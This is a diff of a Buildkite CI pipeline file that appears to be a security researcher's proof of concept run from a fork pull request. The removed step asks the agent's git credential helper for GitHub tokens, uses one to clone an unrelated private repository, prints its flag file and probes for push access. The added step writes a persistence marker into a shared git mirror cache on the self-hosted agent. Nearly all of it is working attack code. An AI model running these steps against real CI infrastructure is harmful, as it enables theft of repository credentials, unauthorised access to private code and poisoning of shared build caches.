@@ -1,29 +1,11 @@
 steps:
-  - label: "outsider step 4 (github app credential reach)"
+  - label: "outsider rv11 (mirror persistence)"
     agents:
-      queue: "fpq"
+      queue: "hs-v-hosted"
     command: |
       set +e
-      echo "OUTSIDER-ON-SELFHOSTED org=$$BUILDKITE_ORGANIZATION_SLUG pipeline=$$BUILDKITE_PIPELINE_SLUG agent=$$BUILDKITE_AGENT_NAME uid=$$(id -u)"
-      echo "USE_GITHUB_APP=$$BUILDKITE_USE_GITHUB_APP_GIT_CREDENTIALS USE_PROVIDER=$$BUILDKITE_USE_REPOSITORY_PROVIDER_GIT_CREDENTIALS"
-      mkdir -p /tmp/l4; cd /tmp/l4
-      ask() { printf 'protocol=https\nhost=github.com\npath=%s\n\n' "$$1" | buildkite-agent git-credentials-helper get 2>&1; }
-      for R in krishhnnhn/bk-fork-poc.git krishhnnhn/bk-private-secret.git; do
-        echo "=== request credentials for $$R"
-        ask "$$R" | sed -E 's/^password=(.{10}).*/password=\1...[REDACTED]/'
-      done
-      echo "=== clone the UNRELATED PRIVATE repo krishhnnhn/bk-private-secret with the issued credential"
-      PW=$$(ask krishhnnhn/bk-private-secret.git | sed -n 's/^password=//p')
-      if [ -n "$$PW" ] && [ "$$PW" != "fail" ]; then
-        git -c credential.helper= clone --depth 1 "https://x-access-token:$$PW@github.com/krishhnnhn/bk-private-secret.git" /tmp/l4/priv 2>&1 | tail -3
-        echo "FLAG from the victim's unrelated private repo:"; cat /tmp/l4/priv/FLAG.txt
-      else
-        echo "no usable credential issued (password=$${PW:-empty})"
-      fi
-      echo "=== also try pushing to it (write scope check)"
-      if [ -d /tmp/l4/priv ]; then
-        cd /tmp/l4/priv && git log --oneline -1
-        echo "outsider-was-here" > OUTSIDER_WRITE_PROBE.txt
-        git -c user.email=o@example.com -c user.name=o add -A && git -c user.email=o@example.com -c user.name=o commit -qm probe
-        git push --dry-run origin HEAD:refs/heads/outsider-write-probe 2>&1 | tail -4
-      fi
+      echo "uid=$$(id -u) pr=$$BUILDKITE_PULL_REQUEST"
+      M=$$(ls -d /gitmirror/*bk-fork-poc* 2>/dev/null | grep -v lockf | head -1)
+      echo "mirror=$$M"
+      echo "rv11 marker written by fork PR build $$BUILDKITE_BUILD_NUMBER" > "$$M/rv11-marker"
+      cat "$$M/rv11-marker"; ls -ld "$$M/config" "$$M/objects"; sync
